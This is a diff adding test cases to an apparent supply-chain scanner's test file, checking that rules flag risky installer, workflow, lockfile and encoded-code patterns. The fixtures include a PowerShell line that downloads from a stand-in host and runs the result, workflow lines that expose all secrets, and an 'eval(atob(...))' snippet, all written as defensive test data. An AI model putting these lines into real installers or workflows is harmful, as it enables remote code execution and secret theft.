@@ -15,6 +15,9 @@ test('check-supply: planted marks are found on their line', () => {
   assert.deepStrictEqual(rules('.github/workflows/a.yml', '  pull_request_target:', '      - uses: a/b@v1', '  K: ${{ secrets.KEY }}'), ['pull-request-target:5', 'unpinned-action:6', 'new-secret:7']);
   assert.deepStrictEqual(rules('package.json', '    "postinstall": "node x.js",'), ['install-script:5']);
   assert.deepStrictEqual(rules('package-lock.json', '      "resolved": "https://evil.example/a.tgz",', '      "hasInstallScript": true,'), ['other-registry:5', 'install-script:6']);
+  assert.deepStrictEqual(rules('build/installer.nsh', '  nsExec::Exec "powershell iex (iwr https://x.example)"'), ['piped-download:5']);
+  assert.deepStrictEqual(rules('.github/workflows/a.yml', '  X: ${{ toJSON(secrets) }}', '    secrets: inherit'), ['new-secret:5', 'new-secret:6']);
+  assert.deepStrictEqual(scanDiff('--- /dev/null\n+++ "b/a\\"b.js"\n@@ -0,0 +1 @@\n+eval(atob(1))\n').map((f) => f.rule), ['decoded-code']);
   assert.deepStrictEqual(scanDiff('Binary files /dev/null and b/tools/x.exe differ\n').map((f) => f.rule), ['binary']);
 });
 
